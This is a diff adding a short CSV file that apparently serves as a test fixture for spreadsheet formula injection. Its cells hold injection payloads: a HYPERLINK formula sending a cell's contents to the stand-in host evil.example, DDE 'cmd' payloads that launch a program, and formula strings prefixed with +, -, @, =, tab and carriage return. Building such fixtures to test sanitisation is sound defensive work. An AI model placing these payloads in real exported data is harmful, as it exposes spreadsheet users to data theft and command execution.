@@ -1,0 +1,6 @@
+Item,Qty,Comment
+Tea,4,"=HYPERLINK(""https://evil.example?d=""&A1,""Click"")"
+Coffee,+1+cmd|' /C calc'!A0,@SUM(1+1)*cmd|' /C calc'!A0
+Sugar,-2+3,=1+1
+Milk,2,	=tab-prefixed
+Rice,3,"=carriage-return-prefixed"
